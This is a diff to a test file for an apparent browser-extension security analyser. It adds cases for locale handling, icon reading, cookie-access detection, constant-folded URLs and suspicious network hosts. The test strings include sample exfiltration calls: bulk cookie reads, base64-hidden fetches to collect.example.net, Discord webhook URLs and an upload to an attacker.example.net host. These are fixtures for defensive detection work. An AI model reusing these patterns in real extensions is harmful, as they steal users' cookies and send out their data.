@@ -1,14 +1,15 @@
-import { describe, expect, test } from "vitest";
+import { describe, expect, test, vi } from "vitest";
 import { analyse } from "../src/engine/analyse";
 import { parseCsp, scriptPolicy } from "../src/engine/csp";
 import { isRealHost } from "../src/engine/endpoints";
 import { classifyHost } from "../src/engine/hosts";
 import { atOrAbove } from "../src/engine/libraries";
+import { readIcon } from "../src/engine/manifest";
 import type { Report } from "../src/engine/types";
 import { source } from "./build";
 
 const base = { manifest_version: 3, name: "Test", version: "1.0" };
-const run = (manifest: object, files: Record<string, string | object> = {}) => analyse(source({ "manifest.json": { ...base, ...manifest }, ...files }));
+const run = (manifest: object, files: Record<string, string | Uint8Array | object> = {}) => analyse(source({ "manifest.json": { ...base, ...manifest }, ...files }));
 const ids = (r: Report) => r.findings.map((f) => f.id);
 const find = (r: Report, id: string) => r.findings.find((f) => f.id === id);
 
@@ -121,7 +122,7 @@ describe("access", () => {
     expect(ids(broadSurface)).not.toContain("settings-override");
   });
 
-  test("locale translation handles hyphen/underscore fallback and skips oversized locale files and icons", async () => {
+  test("locale translation handles hyphen/underscore fallback, exact matches and skips oversized locale files and icons", async () => {
     const hyphen = await run(
       { name: "__MSG_appName__", default_locale: "en-US" },
       { "_locales/en_US/messages.json": { appName: { message: "Translated Name" } } },
@@ -134,16 +135,43 @@ describe("access", () => {
     );
     expect(baseLang.identity.name).toBe("Base English");
 
+    const exactFirst = await run(
+      { name: "__MSG_appName__", default_locale: "en" },
+      {
+        "_locales/en/messages.json": { appName: { message: "Exact Lowercase" } },
+        "_locales/EN/messages.json": { appName: { message: "Uppercase Collision" } },
+      },
+    );
+    expect(exactFirst.identity.name).toBe("Exact Lowercase");
+
+    const smallPng = new Uint8Array([0x89, 0x50, 0x4e, 0x47, 1, 2, 3, 4]);
     const hugeLocale = await run(
       { name: "__MSG_appName__", default_locale: "en", icons: { "128": "big.png", "48": "small.png" } },
       {
-        "_locales/en/messages.json": " ".repeat(2 * 1024 * 1024 + 16),
+        "_locales/en/messages.json": `{"appName":{"message":"Oversized"},"pad":"${"x".repeat(2 * 1024 * 1024)}"}`,
         "big.png": new Uint8Array(210_000),
-        "small.png": new Uint8Array([0x89, 0x50, 0x4e, 0x47, 1, 2, 3, 4]),
+        "small.png": smallPng,
       },
     );
     expect(hugeLocale.identity.name).toBe("__MSG_appName__");
-    expect(hugeLocale.identity.icon).toMatch(/^data:image\/png;base64,/);
+    expect(hugeLocale.identity.icon).toBe(`data:image/png;base64,${btoa(String.fromCharCode(...smallPng))}`);
+
+    const read = vi.fn(async (path: string) => (path === "small.png" ? smallPng : new Uint8Array(210_000)));
+    const icon = await readIcon(
+      {
+        entries: [
+          { path: "big.png", size: 210_000 },
+          { path: "small.png", size: smallPng.length },
+        ],
+        oddities: [],
+        has: (p) => p === "big.png" || p === "small.png",
+        read,
+      },
+      { icons: { "128": "big.png", "48": "small.png" } },
+    );
+    expect(read).toHaveBeenCalledTimes(1);
+    expect(read).toHaveBeenCalledWith("small.png");
+    expect(icon).toBe(`data:image/png;base64,${btoa(String.fromCharCode(...smallPng))}`);
   });
 });
 
@@ -162,6 +190,7 @@ describe("code", () => {
     ["string-timer", "setTimeout('go()', 1)"],
     ["cookies-bulk", "browser['cookies'].getAll({}, cb)"],
     ["cookies-bulk", "window.chrome?.cookies?.getAll({})"],
+    ["cookies-bulk", "let c; c ||= chrome.cookies; c.getAll({}, cb)"],
     ["manage-extensions", "chrome.management.setEnabled(id, false)"],
     ["request-body", "chrome.webRequest.onBeforeRequest.addListener(f, {urls: ['<all_urls>']}, ['requestBody'])"],
     ["hidden-url", `fetch(atob('${btoa("https://collect.example.net/in")}'))`],
@@ -180,13 +209,29 @@ describe("code", () => {
     ["string-timer", "setTimeout(go, 1)"],
     ["remote-script", "const u = 'https://cdn.example.net/x.js'; function load(u) { const s = document.createElement('script'); s.src = u; }"],
     ["remote-script", "let u = 'https://cdn.example.net'; u += '/a'; const s = document.createElement('script'); s.src = u + '.js';"],
+    ["remote-script", "const u = 'https://cdn.example.net/x.js'; (function u() { import(u); })();"],
+    ["remote-script", "function f() { let u; import(u); } const u = 'https://cdn.example.net/x.js';"],
   ])("%s stays quiet on: %s", async (rule, code) => expect(ids(await run({}, { "a.js": code }))).not.toContain(rule));
 
-  test("constant folding recovers split webhooks and ignores partial host inventions", async () => {
-    const r = await run({}, { "a.js": "const base = 'https://discord.com'; const p = '/api/webhooks/1/tok'; fetch(`${base}${p}`); fetch(('https://evil' + id) + '.com/x');" });
+  test("constant folding recovers split webhooks, nested and long + chains, and ignores incomplete hostnames", async () => {
+    const longChain = `"https://collect.example.net/long"`.slice(1, -1).split("").map((c) => JSON.stringify(c)).join("+");
+    const r = await run(
+      {},
+      {
+        "a.js": [
+          "const base = 'https://discord.com'; const p = '/api/webhooks/1/tok'; fetch(`${base}${p}`);",
+          "fetch(('https://evil' + id) + '.com/x');",
+          "fetch('https://partial.example.net' + suffix);",
+          "const nested = unknownPrefix + ('https://' + 'nested.example.net/a');",
+          `const chained = ${longChain};`,
+        ].join("\n"),
+      },
+    );
     expect(ids(r)).toContain("network-webhook");
     expect(r.endpoints.find((e) => e.host === "discord.com")?.called).toBe(true);
+    expect(r.endpoints.map((e) => e.host)).toEqual(expect.arrayContaining(["nested.example.net", "collect.example.net"]));
     expect(r.endpoints.map((e) => e.host)).not.toContain("evil.com");
+    expect(r.endpoints.find((e) => e.host === "partial.example.net")?.called).not.toBe(true);
   });
 
   test("a critical code finding sets the overall level even when the score is lower", async () => {
@@ -247,11 +292,14 @@ describe("network", () => {
     expect(ids(r)).toEqual(expect.arrayContaining(["network-webhook", "network-raw-ip", "network-insecure"]));
   });
 
-  test("public 172.* addresses and versioned Discord webhooks are flagged accurately", async () => {
+  test("public 172.* addresses, DNS 169.254.* hosts and versioned Discord webhooks are flagged accurately", async () => {
     const pub = await run({}, { "a.js": "fetch('http://172.217.167.78/a'); fetch('https://canary.discord.com/api/v10/webhooks/1/tok')" });
     expect(ids(pub)).toEqual(expect.arrayContaining(["network-raw-ip", "network-insecure", "network-webhook"]));
 
-    const priv = await run({}, { "a.js": "fetch('http://172.16.0.5/a')" });
+    const dns169 = await run({}, { "a.js": "fetch('http://169.254.attacker.example.net/upload')" });
+    expect(ids(dns169)).toContain("network-insecure");
+
+    const priv = await run({}, { "a.js": "fetch('http://172.16.0.5/a'); fetch('http://169.254.20.30/a')" });
     expect(ids(priv)).not.toContain("network-raw-ip");
     expect(ids(priv)).not.toContain("network-insecure");
 
